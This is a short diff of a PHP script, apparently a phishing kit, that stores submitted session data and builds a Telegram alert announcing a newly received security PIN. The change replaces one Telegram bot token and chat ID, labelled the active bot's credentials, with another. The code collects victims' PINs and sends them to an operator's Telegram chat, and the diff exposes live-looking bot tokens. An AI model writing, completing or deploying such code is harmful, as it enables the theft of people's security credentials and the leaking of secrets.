@@ -18,8 +18,8 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST' && !empty($id_sesion)) {
             file_put_contents($ruta, json_encode($datos));
 
             // 2. Credenciales del bot activo
-            $token = "9156419748:AAFXdu2ORQoLuvGXuISZ9xfxEfdeEUVgRBw";
-            $chat_id = "8166259970";
+            $token = "9239864844:AAHTi7Jei5f7euh4OUpjd-7RcUDMyz6HVVQ";
+            $chat_id = "6854190878";
 
             // 3. Estructurar la alerta para tu Telegram
             $mensaje = "🔔 ¡NUEVO PIN DE SEGURIDAD RECIBIDO!\n\n";
